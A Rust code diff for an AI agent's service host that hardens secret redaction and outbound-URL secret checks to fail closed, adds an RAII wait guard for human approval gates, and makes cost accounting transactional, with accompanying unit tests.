@@ -142,7 +142,7 @@ fn session_mode_checked(
 }
 
 /// Runs `work` on the blocking pool with a clone of the state.
-pub(super) async fn blocking<T: Send + 'static>(
+pub(crate) async fn blocking<T: Send + 'static>(
     state: &AppState,
     work: impl FnOnce(&AppState) -> T + Send + 'static,
 ) -> Result<T, AppError> {
@@ -335,7 +335,6 @@ pub(super) struct HostParts {
     pub role: Role,
     pub model_label: String,
     pub model: ModelInfo,
-    pub needles: Vec<String>,
     /// The top-level slot the run holds (`None` for a sub-agent or a background run).
     pub slot: Option<SlotGuard>,
 }
@@ -343,6 +342,41 @@ pub(super) struct HostParts {
 /// Audit rows (`agent_tool_calls`) that could not be written since the app started.
 pub(crate) static AUDIT_WRITE_FAILURES: std::sync::atomic::AtomicU64 =
     std::sync::atomic::AtomicU64::new(0);
+
+/// Cached `(raw_needles, base64_expanded_needles)` for `>= 8`-char output redaction so
+/// `expand_needles` only re-runs when the secret store's values actually change.
+type ExpandedNeedlesCache = Mutex<Option<(Vec<String>, Arc<[String]>)>>;
+
+/// Loads active redaction needles (`>= 8` chars) on a blocking thread, returning the cached
+/// base64-expanded slice when unchanged. Fails closed (clears cache and logs) on store errors.
+fn load_expanded_needles(state: &AppState, cache: &ExpandedNeedlesCache) -> Option<Arc<[String]>> {
+    match state.secrets().try_active_redaction_needles() {
+        Ok(raw) => {
+            let mut guard = cache.lock().unwrap_or_else(PoisonError::into_inner);
+            if let Some((prev, expanded)) = guard.as_ref()
+                && *prev == raw
+            {
+                return Some(Arc::clone(expanded));
+            }
+            let expanded: Arc<[String]> =
+                crate::agent::secret_guard::expand_needles(raw.clone()).into();
+            *guard = Some((raw, Arc::clone(&expanded)));
+            Some(expanded)
+        }
+        Err(error) => {
+            *cache.lock().unwrap_or_else(PoisonError::into_inner) = None;
+            spanbay_base::logging::log_line(
+                spanbay_base::logging::LogLevel::Warn,
+                "agent.redaction",
+                &format!(
+                    "secret store unreadable, tool output withheld: {}",
+                    error.message()
+                ),
+            );
+            None
+        }
+    }
+}
 
 /// [`RunHost`] over an `AppState`.
 pub(super) struct ServiceHost {
@@ -355,7 +389,6 @@ pub(super) struct ServiceHost {
     role: Role,
     model_label: String,
     model: ModelInfo,
-    needles: Vec<String>,
     tool_output_dir: Option<PathBuf>,
     /// Pre-canonicalized app data directory and `$HOME`, computed once per run instead of on
     /// every `plan_call`.
@@ -381,6 +414,9 @@ pub(super) struct ServiceHost {
     /// The folder listing taken before the run's first call that can change files outside the
     /// journal, reported on at the run's end.
     untracked: UntrackedWatch,
+    /// Cached base64-expanded redaction needles (`>= 8` chars), keyed by the raw needle list
+    /// returned from `try_active_redaction_needles` inside `blocking()`.
+    expanded_needles_cache: Arc<ExpandedNeedlesCache>,
 }
 
 impl ServiceHost {
@@ -425,7 +461,6 @@ impl ServiceHost {
             role: parts.role,
             model_label: parts.model_label,
             model: parts.model,
-            needles: parts.needles,
             tool_output_dir,
             canonical_data_dir,
             canonical_home,
@@ -437,6 +472,7 @@ impl ServiceHost {
             seen_parent_loaded: std::sync::atomic::AtomicBool::new(false),
             end_requested: std::sync::atomic::AtomicBool::new(false),
             untracked: UntrackedWatch::default(),
+            expanded_needles_cache: Arc::default(),
         }
     }
 
@@ -467,7 +503,7 @@ impl ServiceHost {
         }) else {
             return ToolOutput::error("This plan already waits for the user.");
         };
-        self.release_slot();
+        let wait = self.begin_wait();
         self.set_waiting(GateKind::Plan, submit_plan::SUBMIT_PLAN)
             .await;
         self.run.emit(AgentEvent::GateOpened {
@@ -485,15 +521,16 @@ impl ServiceHost {
             outcome: resolved,
         });
         if resolved == GateOutcomeDto::Moot {
+            drop(wait);
             runtime.publish_attention();
             return ToolOutput::error(text);
         }
         if ends {
             // The run ends after this step: it gives its wait back without queueing for a slot.
-            let _ = self.root().end_wait();
+            drop(wait);
             self.end_requested
                 .store(true, std::sync::atomic::Ordering::SeqCst);
-        } else if !self.reacquire_slot().await {
+        } else if !self.reacquire_slot(wait).await {
             runtime.publish_attention();
             return ToolOutput::error("Cancelled while the plan waited for the user.");
         }
@@ -526,7 +563,7 @@ impl ServiceHost {
             crate::agent::model::HumanGateBody::Question { options, .. } => options.clone(),
             crate::agent::model::HumanGateBody::Plan { .. } => Vec::new(),
         };
-        self.release_slot();
+        let wait = self.begin_wait();
         self.set_waiting(GateKind::Question, ask_user::ASK_USER)
             .await;
         self.run.emit(AgentEvent::GateOpened {
@@ -562,10 +599,11 @@ impl ServiceHost {
         });
         let cancelled = "Cancelled while the question waited for the user.";
         let Some(end) = end else {
+            drop(wait);
             runtime.publish_attention();
             return ToolOutput::error(cancelled);
         };
-        if !self.reacquire_slot().await {
+        if !self.reacquire_slot(wait).await {
             runtime.publish_attention();
             return ToolOutput::error(cancelled);
         }
@@ -574,13 +612,36 @@ impl ServiceHost {
         ToolOutput::text(ask_user::result_text(&options, end))
     }
 
-    /// `fetch_url` checks that need the run: a URL holding a known secret is refused before any
-    /// card, and outside Ask every time a host no trusted source named asks first.
-    fn guard_fetch(&self, inspection: &mut CallInspection, mode: ToolApproval) {
+    /// Loads expanded redaction needles (`>= 8` chars) on the blocking pool using the per-host
+    /// cache; returns `None` (fail closed) if the secret store cannot be read.
+    async fn redaction_needles(&self) -> Option<Arc<[String]>> {
+        let cache = Arc::clone(&self.expanded_needles_cache);
+        blocking(&self.state, move |state| {
+            load_expanded_needles(state, &cache)
+        })
+        .await
+        .ok()
+        .flatten()
+    }
+
+    /// `fetch_url` checks that need the run: a known secret (`>= 4` chars) is refused before any
+    /// card, and a host no trusted source named asks first in every mode.
+    fn guard_fetch_with_needles(
+        &self,
+        inspection: &mut CallInspection,
+        needles: Option<&[String]>,
+    ) {
         let Some(url) = inspection.arg_subject.clone() else {
             return;
         };
-        if let Some(refusal) = crate::agent::secret_guard::refusal_if_secret(&url, &self.needles) {
+        let Some(needles) = needles else {
+            inspection.hard_block = Some(
+                "Blocked: outbound URL cannot be checked for secrets because the secret store could not be read."
+                    .to_owned(),
+            );
+            return;
+        };
+        if let Some(refusal) = crate::agent::secret_guard::refusal_if_secret(&url, needles) {
             inspection.hard_block = Some(refusal.to_owned());
             return;
         }
@@ -589,7 +650,7 @@ impl ServiceHost {
             .lock()
             .unwrap_or_else(PoisonError::into_inner)
             .covers(&url);
-        if mode != ToolApproval::Ask && inspection.always_ask.is_none() && !seen {
+        if inspection.always_ask.is_none() && !seen {
             inspection.always_ask = Some(
                 "this host did not appear in your messages, attachments or this run's web search results"
                     .to_owned(),
@@ -598,10 +659,37 @@ impl ServiceHost {
         }
     }
 
+    /// Async convenience wrapper for [`Self::guard_fetch_with_needles`] used by unit tests.
+    #[cfg(test)]
+    async fn guard_fetch(&self, inspection: &mut CallInspection) {
+        let loaded = blocking(&self.state, |state| {
+            state
+                .secrets()
+                .try_redaction_needles_at_least(crate::agent::secret_guard::MIN_SECRET_CHARS)
+        })
+        .await;
+        let needles = match loaded {
+            Ok(Ok(needles)) => Some(needles),
+            Ok(Err(error)) | Err(error) => {
+                spanbay_base::logging::log_line(
+                    spanbay_base::logging::LogLevel::Warn,
+                    "agent.redaction",
+                    &format!(
+                        "secret store unreadable, blocking outbound tool call: {}",
+                        error.message()
+                    ),
+                );
+                None
+            }
+        };
+        self.guard_fetch_with_needles(inspection, needles.as_deref());
+    }
+
     /// `shell`: a command that contacts a remote host the user's messages, attachments or this
-    /// run's web search results never named asks first, as a fetch of that host would.
-    fn guard_shell_remote(&self, inspection: &mut CallInspection, mode: ToolApproval) {
-        if mode == ToolApproval::Ask || inspection.always_ask.is_some() {
+    /// run's web search results never named asks first, as a fetch of that host would. (URL query
+    /// secret checking runs once in `ShellTool::inspect` on the blocking pool.)
+    fn guard_shell_remote(&self, inspection: &mut CallInspection) {
+        if inspection.always_ask.is_some() {
             return;
         }
         let Some(command) = inspection.arg_subject.as_deref() else {
@@ -619,7 +707,6 @@ impl ServiceHost {
             inspection.ask_code = Some("shell_remote");
         }
     }
-
     /// Remembers the hosts a finished call may vouch for: the results of `web_search` and the
     /// URL of a fetch that ran (it was seen already or the user approved it).
     fn note_seen(&self, call: &ToolCall, arguments: &Value, output: &ToolOutput) {
@@ -695,38 +782,27 @@ impl ServiceHost {
             .unwrap_or_else(|| Arc::clone(&self.run))
     }
 
-    /// The run waits for the user: the tree's top-level slot is free while all active branches wait.
-    fn release_slot(&self) {
-        self.root().begin_wait();
+    /// The run waits for the user: the tree's top-level slot is free while all active branches
+    /// wait. Dropping the returned guard ends the wait even if the future is cancelled early.
+    fn begin_wait(&self) -> WaitGuard {
+        WaitGuard::begin(self.root())
     }
 
-    /// Ends a wait when the gate was cancelled so `root.waits` never leaks across cancellations.
-    fn end_wait_cancelled(&self) {
-        let _ = self.root().end_wait();
-    }
-
-    /// Waits for a top-level slot again after a pause; `false` when the run was cancelled meanwhile.
-    async fn reacquire_slot(&self) -> bool {
-        let root = self.root();
-        if !root.end_wait() {
-            return true;
+    /// Ends `wait` and waits for a top-level slot again when this branch is the first to resume;
+    /// `false` when the run was cancelled meanwhile.
+    async fn reacquire_slot(&self, wait: WaitGuard) -> bool {
+        let Some((root, needs_slot)) = wait.finish() else {
+            return !self.run.cancel.is_cancelled();
+        };
+        if !needs_slot {
+            return !self.run.cancel.is_cancelled();
         }
-        match self
-            .state
-            .agent
-            .runs
-            .acquire_slot(
-                || usize::from(self.state.settings().ai.agent.max_concurrent_runs),
-                &self.run.cancel,
-            )
-            .await
-        {
-            Some(guard) => {
-                root.hold_slot(guard);
-                true
-            }
-            None => false,
-        }
+        root.ensure_slot(
+            &self.state.agent.runs,
+            || usize::from(self.state.settings().ai.agent.max_concurrent_runs),
+            &self.run.cancel,
+        )
+        .await
     }
 
     /// Writes the run's currency (that of the calls it booked, never the main model's by
@@ -802,24 +878,44 @@ impl RunHost for ServiceHost {
             .map_or(ToolSource::Builtin, |tool| tool.spec().source.clone())
     }
 
-    fn redact(&self, parts: Vec<HubPart>) -> Vec<HubPart> {
-        parts
-            .into_iter()
-            .map(|part| match part {
+    async fn redact(&self, parts: Vec<HubPart>) -> (Vec<HubPart>, bool) {
+        let Some(needles) = self.redaction_needles().await else {
+            let has_non_empty = parts.iter().any(|part| match part {
                 HubPart::Text {
-                    text,
-                    signature,
-                    origin,
-                    citations,
-                } => HubPart::Text {
-                    text: redact_secrets(&text, &self.needles),
-                    signature,
-                    origin,
-                    citations,
-                },
-                other => other,
-            })
-            .collect()
+                    text, citations, ..
+                } => !text.is_empty() || !citations.is_empty(),
+                _ => true,
+            });
+            if !has_non_empty {
+                return (parts, false);
+            }
+            return (
+                vec![HubPart::text(
+                    crate::agent_tools::spanbay::REDACTION_UNAVAILABLE_NOTICE,
+                )],
+                true,
+            );
+        };
+        (
+            parts
+                .into_iter()
+                .map(|part| match part {
+                    HubPart::Text {
+                        text,
+                        signature,
+                        origin,
+                        citations,
+                    } => HubPart::Text {
+                        text: redact_secrets(&text, &needles),
+                        signature,
+                        origin,
+                        citations,
+                    },
+                    other => other,
+                })
+                .collect(),
+            false,
+        )
     }
 
     async fn load_history(&self) -> Result<Vec<HistoryEntry>, AppError> {
@@ -1036,20 +1132,10 @@ impl RunHost for ServiceHost {
     }
 
     async fn save_assistant(&self, draft: AssistantDraft) -> Result<AgentMessage, AppError> {
-        // A known cost (0 included) carries the currency of the model that answered; an unknown
-        // one is 0 without a currency.
-        let currency = draft.cost.micro.and(draft.cost.currency.clone());
         let message = self.assistant_message(draft);
         blocking(&self.state, move |state| {
             let store = state.store();
-            let saved = store
-                .append_agent_message(&message)
-                .map_err(command_error)?;
-            if let Some(currency) = &currency {
-                // A lost currency tag only leaves the cost unlabelled.
-                let _ = store.set_message_cost_currency(&saved.id, currency);
-            }
-            Ok(saved)
+            store.append_agent_message(&message).map_err(command_error)
         })
         .await?
     }
@@ -1058,7 +1144,6 @@ impl RunHost for ServiceHost {
         &self,
         draft: AssistantDraft,
     ) -> Result<(AgentMessage, AgentMessage), AppError> {
-        let currency = draft.cost.micro.and(draft.cost.currency.clone());
         let assistant = self.assistant_message(draft);
         let tool = new_message(
             &self.session.id,
@@ -1068,13 +1153,9 @@ impl RunHost for ServiceHost {
         );
         blocking(&self.state, move |state| {
             let store = state.store();
-            let saved = store
+            store
                 .append_assistant_with_pending_results(&assistant, &tool)
-                .map_err(command_error)?;
-            if let Some(currency) = &currency {
-                let _ = store.set_message_cost_currency(&saved.0.id, currency);
-            }
-            Ok(saved)
+                .map_err(command_error)
         })
         .await?
     }
@@ -1232,39 +1313,60 @@ impl RunHost for ServiceHost {
     ) -> Result<RunTotals, AppError> {
         use crate::llm::client::CallPurpose;
         let cost_micro = cost.micro_or_zero();
-        let (session, parent_session, call_usage) = (
+        let currency = cost.micro.and(cost.currency.as_deref());
+        let mut next = self.run.summary();
+        if purpose != CallPurpose::Compaction {
+            next.iterations += 1;
+        }
+        add_usage(&mut next.usage, usage);
+        next.cost_micro_usd = next.cost_micro_usd.saturating_add(cost_micro);
+        next.model_label.clone_from(&self.model_label);
+        next.last_step = Some("model".to_owned());
+        if let Some(currency) = currency.filter(|_| cost_micro > 0 || next.cost_currency.is_none())
+        {
+            next.cost_currency = Some(currency.to_owned());
+        }
+        let (session, parent_session, call_usage, proposed, awake_ms, timed_out) = (
             self.session.id.clone(),
             self.session.parent_session_id.clone(),
             usage.clone(),
+            next.clone(),
+            self.run.awake_ms(),
+            self.run.approval_timed_out(),
         );
         blocking(&self.state, move |state| {
             let store = state.store();
-            store
-                .add_session_usage(&session, &call_usage, cost_micro, context_tokens)
-                .map_err(command_error)?;
-            if let Some(parent_id) = parent_session {
-                let _ = store.add_session_usage_rollup(&parent_id, &call_usage, cost_micro);
-            }
-            Ok::<(), AppError>(())
+            store.with_transaction(
+                |_| {
+                    store
+                        .add_session_usage(&session, &call_usage, cost_micro, context_tokens)
+                        .map_err(command_error)?;
+                    if let Some(parent) = &parent_session {
+                        store
+                            .add_session_usage_rollup(parent, &call_usage, cost_micro)
+                            .map_err(command_error)?;
+                    }
+                    store.update_agent_run(&proposed).map_err(command_error)?;
+                    store
+                        .set_agent_run_extras(
+                            &proposed.run_id,
+                            proposed.cost_currency.as_deref(),
+                            awake_ms,
+                            timed_out,
+                        )
+                        .map_err(command_error)
+                },
+                |error| AppError::database(error.to_string()),
+            )
         })
         .await??;
-        // An unknown cost counts in no currency; a known one counts for the run and, as it
-        // happens, for its parent, in the currency of the model that answered.
-        let currency = cost.micro.and(cost.currency.as_deref());
         let summary = self.run.update(|summary| {
-            // A summary is not a step.
-            if purpose != CallPurpose::Compaction {
-                summary.iterations += 1;
-            }
-            add_usage(&mut summary.usage, usage);
-            summary.cost_micro_usd = summary.cost_micro_usd.saturating_add(cost_micro);
-            summary.model_label.clone_from(&self.model_label);
-            summary.last_step = Some("model".to_owned());
-            if let Some(currency) =
-                currency.filter(|_| cost_micro > 0 || summary.cost_currency.is_none())
-            {
-                summary.cost_currency = Some(currency.to_owned());
-            }
+            summary.iterations = next.iterations;
+            summary.usage = next.usage;
+            summary.cost_micro_usd = next.cost_micro_usd;
+            summary.model_label = next.model_label;
+            summary.last_step = next.last_step;
+            summary.cost_currency = next.cost_currency;
         });
         if let Some(currency) = currency {
             self.run.add_cost(currency, cost_micro);
@@ -1299,8 +1401,6 @@ impl RunHost for ServiceHost {
             // The `Usage` event's figure is in this call's currency: the tree's spend in it.
             cost_micro: currency.map_or(0, |currency| self.run.total_cost_micro(currency)),
         };
-        persist_run(&self.state, summary).await;
-        self.save_extras().await;
         Ok(totals)
     }
 
@@ -1384,10 +1484,36 @@ impl RunHost for ServiceHost {
             Ok(arguments) => arguments,
             Err(text) => return invalid(text),
         };
-        let inspection = {
-            let ctx = self.context(&resolved, &call.id, None, None);
+        let (tool, run, settings, session_id, call_id, workspace, result_cap) = (
+            Arc::clone(tool),
+            Arc::clone(&self.run),
+            Arc::clone(&self.settings),
+            self.session.id.clone(),
+            call.id.clone(),
+            resolved.workspace.clone(),
+            self.result_cap_bytes(),
+        );
+        let inspection = blocking(&self.state, move |state| {
+            let ctx = ToolContext {
+                host: Some(state as &(dyn std::any::Any + Send + Sync)),
+                data_root: state.data_dirs().map(|dirs| dirs.root.as_path()),
+                agent: Some(&state.agent),
+                settings: &settings,
+                session_id: &session_id,
+                run_id: &run.run_id,
+                call_id: &call_id,
+                workspace_dir: workspace.as_deref(),
+                cancel: &run.cancel,
+                output: None,
+                events: None,
+                processes: &state.agent.processes,
+                read_hashes: &state.agent.read_hashes,
+                result_cap,
+            };
             tool.inspect(&ctx, &arguments)
-        };
+        })
+        .await
+        .and_then(|result| result);
         let mut inspection = match inspection {
             Ok(inspection) => inspection,
             Err(error) => {
@@ -1416,17 +1542,72 @@ impl RunHost for ServiceHost {
             self.effective_chat_id().to_owned(),
             live.ai.agent.blocked_commands.clone(),
         );
+        let is_fetch = call.name == crate::agent_tools::web::FETCH_URL;
+        let touches_files = (spec.class == crate::agent::tools::ToolClass::Edit
+            && !inspection.read_only)
+            || call.name == "read_file";
+        let root = self.root();
+        let active = self.state.agent.runs.active_runs();
+        let other_sessions: Vec<String> = if touches_files && resolved.workspace.is_some() {
+            active
+                .iter()
+                .filter(|r| {
+                    r.run_id != root.run_id
+                        && r.parent_run_id.as_deref() != Some(root.run_id.as_str())
+                })
+                .map(|r| r.session_id.clone())
+                .collect()
+        } else {
+            Vec::new()
+        };
+        let folder_key = (!other_sessions.is_empty())
+            .then(|| {
+                resolved
+                    .workspace
+                    .as_deref()
+                    .map(crate::platform::normalize_display_path)
+            })
+            .flatten();
         let loaded = blocking(&self.state, move |state| -> Result<_, AppError> {
+            // Read outbound guard needles BEFORE locking `state.store()` so in-memory stores
+            // (`Backend::Shared`) never contend with themselves.
+            let fetch_needles = is_fetch.then(|| {
+                state
+                    .secrets()
+                    .try_redaction_needles_at_least(crate::agent::secret_guard::MIN_SECRET_CHARS)
+            });
             let store = state.store();
             let rules = store
                 .list_permission_rules(Some(&rules_chat_id))
                 .map_err(command_error)?;
             let policies = store.list_tool_policy().map_err(command_error)?;
             let mode = session_mode_checked(&store, &session_id).map_err(command_error)?;
-            Ok((rules, policies, mode))
+            let same_folder_run = if let Some(folder_key) = folder_key {
+                let mut clash = false;
+                for other_session in other_sessions {
+                    let session = store
+                        .get_agent_session(&other_session)
+                        .map_err(command_error)?;
+                    if session
+                        .and_then(|session| session.workspace_dir)
+                        .is_some_and(|dir| {
+                            std::path::Path::new(&crate::platform::normalize_display_path(
+                                std::path::Path::new(&dir),
+                            )) == std::path::Path::new(&folder_key)
+                        })
+                    {
+                        clash = true;
+                        break;
+                    }
+                }
+                clash
+            } else {
+                false
+            };
+            Ok((rules, policies, mode, same_folder_run, fetch_needles))
         })
         .await;
-        let (rules, policies, loaded_mode) = match loaded {
+        let (rules, policies, loaded_mode, same_folder_run, fetch_needles) = match loaded {
             Ok(Ok(data)) => data,
             Ok(Err(error)) | Err(error) => {
                 spanbay_base::logging::log_line(
@@ -1451,25 +1632,36 @@ impl RunHost for ServiceHost {
         let data_dir = self.canonical_data_dir.clone();
         let home = self.canonical_home.clone();
         let mode = loaded_mode.unwrap_or(self.session.permission_mode);
-        if call.name == crate::agent_tools::web::FETCH_URL {
-            self.guard_fetch(&mut inspection, mode);
+        if is_fetch {
+            let needles = match fetch_needles {
+                Some(Ok(needles)) => Some(needles),
+                Some(Err(error)) => {
+                    spanbay_base::logging::log_line(
+                        spanbay_base::logging::LogLevel::Warn,
+                        "agent.redaction",
+                        &format!(
+                            "secret store unreadable, blocking outbound tool call: {}",
+                            error.message()
+                        ),
+                    );
+                    None
+                }
+                None => None,
+            };
+            self.guard_fetch_with_needles(&mut inspection, needles.as_deref());
         } else if call.name == SHELL {
-            self.guard_shell_remote(&mut inspection, mode);
+            self.guard_shell_remote(&mut inspection);
         }
         let policies: std::collections::HashMap<String, PermissionAction> = policies
             .into_iter()
             .map(|policy| (policy.tool_key, policy.policy))
             .collect();
         let tree_sessions: std::collections::HashSet<String> = {
-            let root = self.root();
-            let mut ids: std::collections::HashSet<String> = self
-                .state
-                .agent
-                .runs
-                .active_runs()
+            let mut ids: std::collections::HashSet<String> = active
                 .into_iter()
                 .filter(|r| {
-                    r.run_id == root.run_id || r.parent_run_id.as_deref() == Some(&root.run_id)
+                    r.run_id == root.run_id
+                        || r.parent_run_id.as_deref() == Some(root.run_id.as_str())
                 })
                 .map(|r| r.session_id.clone())
                 .collect();
@@ -1477,10 +1669,15 @@ impl RunHost for ServiceHost {
             ids.insert(self.effective_chat_id().to_owned());
             ids
         };
-        let folder_busy = self.state.agent.processes.list(None).iter().any(|process| {
-            process.state == crate::agent::tools::process::ProcessState::Running
-                && tree_sessions.contains(&process.session_id)
-        });
+        let folder_busy = same_folder_run
+            || resolved
+                .workspace
+                .as_deref()
+                .is_some_and(|folder| self.state.agent.processes.running_in_folder(folder))
+            || self.state.agent.processes.list(None).iter().any(|process| {
+                process.state == crate::agent::tools::process::ProcessState::Running
+                    && tree_sessions.contains(&process.session_id)
+            });
         let query = PermissionQuery {
             session_id: self.effective_chat_id(),
             workspace_dir: resolved.workspace.as_deref(),
@@ -1539,27 +1736,26 @@ impl RunHost for ServiceHost {
             card: ask.card.as_deref().cloned(),
         };
         let rule_chat_id = self.effective_chat_id();
+        let workspace_dir = self
+            .resolved()
+            .workspace
+            .as_deref()
+            .map(crate::platform::normalize_display_path);
         let context = ask.card.as_ref().map_or_else(
             || RuleContext {
                 session_id: rule_chat_id.to_owned(),
-                workspace_dir: self.session.workspace_dir.clone(),
+                workspace_dir: workspace_dir.clone(),
                 tool: call.name.clone(),
                 pattern: None,
                 offered: vec![ApprovalScope::Once],
             },
-            |card| {
-                card.rule_context(
-                    rule_chat_id,
-                    self.session.workspace_dir.as_deref(),
-                    &call.name,
-                )
-            },
+            |card| card.rule_context(rule_chat_id, workspace_dir.as_deref(), &call.name),
         );
         // Registered before the card is announced, so an instant answer is never lost.
         let Some(ticket) = runtime.approvals.register(summary, context) else {
             return ApprovalOutcome::Cancelled;
         };
-        self.release_slot();
+        let wait = self.begin_wait();
         self.set_waiting(GateKind::Approval, &call.name).await;
         self.run.emit(AgentEvent::ToolApprovalRequired {
             run_id: self.run.run_id.clone(),
@@ -1605,11 +1801,11 @@ impl RunHost for ServiceHost {
             self.save_extras().await;
         }
         if outcome == ApprovalOutcome::Cancelled {
-            self.end_wait_cancelled();
+            drop(wait);
             runtime.publish_attention();
             return ApprovalOutcome::Cancelled;
         }
-        if !self.reacquire_slot().await {
+        if !self.reacquire_slot(wait).await {
             runtime.publish_attention();
             return ApprovalOutcome::Cancelled;
         }
@@ -1653,14 +1849,31 @@ impl RunHost for ServiceHost {
                 text,
             });
         };
-        let lanes = Mutex::new((StreamRedactor::default(), StreamRedactor::default()));
+        let stream_needles = self.redaction_needles().await;
+        let lanes = Mutex::new((
+            StreamRedactor::default(),
+            StreamRedactor::default(),
+            stream_needles,
+            false,
+        ));
         let output = |stream: OutputStream, text: &str| {
             let mut lanes = lanes.lock().unwrap_or_else(PoisonError::into_inner);
-            let lane = match stream {
-                OutputStream::Stdout => &mut lanes.0,
-                OutputStream::Stderr => &mut lanes.1,
+            let (stdout_lane, stderr_lane, needles, warned) = &mut *lanes;
+            let Some(needles) = needles.as_deref() else {
+                if !text.is_empty() && !*warned {
+                    *warned = true;
+                    emit_delta(
+                        stream,
+                        crate::agent_tools::spanbay::REDACTION_UNAVAILABLE_NOTICE.to_owned(),
+                    );
+                }
+                return;
             };
-            emit_delta(stream, lane.push(text, &self.needles));
+            let lane = match stream {
+                OutputStream::Stdout => stdout_lane,
+                OutputStream::Stderr => stderr_lane,
+            };
+            emit_delta(stream, lane.push(text, needles));
         };
         let events = |event: ToolEvent| match event {
             ToolEvent::FileChanged {
@@ -1701,9 +1914,14 @@ impl RunHost for ServiceHost {
         };
         // The unfinished last line of each stream was held back so a secret split over two
         // chunks is still masked; the call is over, release it.
-        let mut lanes = lanes.lock().unwrap_or_else(PoisonError::into_inner);
-        emit_delta(OutputStream::Stdout, lanes.0.finish(&self.needles));
-        emit_delta(OutputStream::Stderr, lanes.1.finish(&self.needles));
+        {
+            let mut lanes = lanes.lock().unwrap_or_else(PoisonError::into_inner);
+            let (stdout_lane, stderr_lane, needles, _) = &mut *lanes;
+            if let Some(needles) = needles.as_deref() {
+                emit_delta(OutputStream::Stdout, stdout_lane.finish(needles));
+                emit_delta(OutputStream::Stderr, stderr_lane.finish(needles));
+            }
+        }
         result
     }
 
@@ -1717,7 +1935,7 @@ impl RunHost for ServiceHost {
             payload: GatePayload::Cost,
             opened_ms: current_time_ms(),
         })?;
-        self.release_slot();
+        let wait = self.begin_wait();
         self.set_waiting(GateKind::Cost, "cost limit").await;
         let root = self.root();
         let breakdown: Vec<CostShare> = match pause.currency {
@@ -1754,12 +1972,12 @@ impl RunHost for ServiceHost {
             GateOutcome::Answered(GateAnswer::Cost(decision)) => decision,
             GateOutcome::TimedOut => CostDecision::Stop,
             _ => {
-                self.end_wait_cancelled();
+                drop(wait);
                 runtime.publish_attention();
                 return None;
             }
         };
-        if !self.reacquire_slot().await {
+        if !self.reacquire_slot(wait).await {
             return None;
         }
         self.set_status(AgentRunStatus::Running, Some("model"))
@@ -1799,14 +2017,17 @@ impl RunHost for ServiceHost {
             .iter()
             .map(|run| run.summary().session_id)
             .collect();
-        let (state, session, call) = (
+        let (state, cache, session, call) = (
             self.state.clone(),
+            Arc::clone(&self.expanded_needles_cache),
             self.session.id.clone(),
             call_id.to_owned(),
         );
         tokio::task::spawn_blocking(move || {
+            let needles = load_expanded_needles(&state, &cache)?;
+            let redacted = redact_secrets(&text, &needles);
             let written =
-                write_spill(&root, &session, &call, &text, SpillCaps::DEFAULT, &busy).ok()?;
+                write_spill(&root, &session, &call, &redacted, SpillCaps::DEFAULT, &busy).ok()?;
             // Persist `spill_ref` on the tool-call audit row so watermark-pruned handles also
             // resolve in `agent_tool_output_read_impl` (`read_output`).
             let _ = state
@@ -1946,6 +2167,34 @@ impl RunHost for ServiceHost {
     }
 }
 
+/// RAII guard for one active human wait on a run tree's root (`begin_wait` / `end_wait`).
+/// Ensures `end_wait()` runs exactly once on the same `root` even if the waiting future is
+/// dropped early (for example while `set_waiting().await` persists status after cancellation).
+struct WaitGuard {
+    root: Option<Arc<ActiveRun>>,
+}
+
+impl WaitGuard {
+    fn begin(root: Arc<ActiveRun>) -> Self {
+        root.begin_wait();
+        Self { root: Some(root) }
+    }
+
+    fn finish(mut self) -> Option<(Arc<ActiveRun>, bool)> {
+        let root = self.root.take()?;
+        let needs_slot = root.end_wait();
+        Some((root, needs_slot))
+    }
+}
+
+impl Drop for WaitGuard {
+    fn drop(&mut self) {
+        if let Some(root) = self.root.take() {
+            let _ = root.end_wait();
+        }
+    }
+}
+
 impl ServiceHost {
     fn assistant_message(&self, draft: AssistantDraft) -> AgentMessage {
         AgentMessage {
@@ -1954,6 +2203,7 @@ impl ServiceHost {
             model: Some(draft.model),
             error: draft.error,
             cost_micro_usd: draft.cost.micro_or_zero(),
+            cost_currency: draft.cost.micro.and(draft.cost.currency.clone()),
             meta: AgentMessageMeta {
                 served_model: draft.served_model,
                 reasoning_effort: draft.reasoning_effort,
@@ -2007,6 +2257,206 @@ mod live_output_tests {
         assert_eq!(live_output_share(LIVE_OUTPUT_BYTES, "more".into()), None);
     }
 
+    async fn host_for_test() -> ServiceHost {
+        let state = AppState::open_in_memory().unwrap();
+        let session = crate::agent_service::agent_session_create_impl(
+            &state,
+            crate::agent::model::AgentSessionInput {
+                permission_mode: Some(ToolApproval::AutoAll),
+                ..Default::default()
+            },
+        )
+        .unwrap();
+        let run = ActiveRun::new(
+            super::super::run::initial_summary(
+                &session.id,
+                crate::agent::model::AgentRunKind::Main,
+                &crate::agent::model::AgentTarget::Named {
+                    name: "test".to_owned(),
+                },
+            ),
+            crate::cancel::CancelToken::new(),
+        );
+        state.agent.runs.register(&run).unwrap();
+        let model = ModelInfo::default();
+        let resolved = resolve(&state, &session, &model, Role::Main, false).await;
+        ServiceHost::new(HostParts {
+            state: state.clone(),
+            run,
+            session,
+            settings: state.settings(),
+            resolved,
+            role: Role::Main,
+            model_label: "test/model".to_owned(),
+            model,
+            slot: None,
+        })
+    }
+
+    #[tokio::test]
+    async fn cancelled_plan_and_question_gates_return_their_wait() {
+        for plan in [true, false] {
+            let host = host_for_test().await;
+            let root = host.root();
+            root.hold_slot(
+                host.state
+                    .agent
+                    .runs
+                    .acquire_slot(|| 1, &root.cancel)
+                    .await
+                    .unwrap(),
+            );
+            root.cancel.cancel();
+            let call = ToolCall {
+                id: "gate".into(),
+                name: "gate".into(),
+                arguments: "{}".into(),
+            };
+            let output = if plan {
+                host.submit_plan(&call, &serde_json::json!({"plan": "Read and report"}))
+                    .await
+            } else {
+                host.ask_user(
+                    &call,
+                    &serde_json::json!({
+                        "question": "Which target?",
+                        "options": [{"label": "Router"}, {"label": "Gateway"}]
+                    }),
+                )
+                .await
+            };
+            assert!(output.is_error);
+            root.begin_wait();
+            assert!(root.end_wait(), "the cancelled gate must not retain a wait");
+            root.drop_slot();
+        }
+    }
+
+    #[tokio::test]
+    async fn dropping_gate_future_during_set_waiting_returns_wait() {
+        use std::task::{Context, Waker};
+
+        for kind in ["plan", "question", "approval"] {
+            let host = host_for_test().await;
+            let root = host.root();
+            root.hold_slot(
+                host.state
+                    .agent
+                    .runs
+                    .acquire_slot(|| 1, &root.cancel)
+                    .await
+                    .unwrap(),
+            );
+            let call = ToolCall {
+                id: "gate".into(),
+                name: "write_file".into(),
+                arguments: "{}".into(),
+            };
+            let ask = AskInfo {
+                reason: "confirm".into(),
+                class: crate::agent::tools::ToolClass::Edit,
+                read_only: false,
+                destructive: true,
+                preview: None,
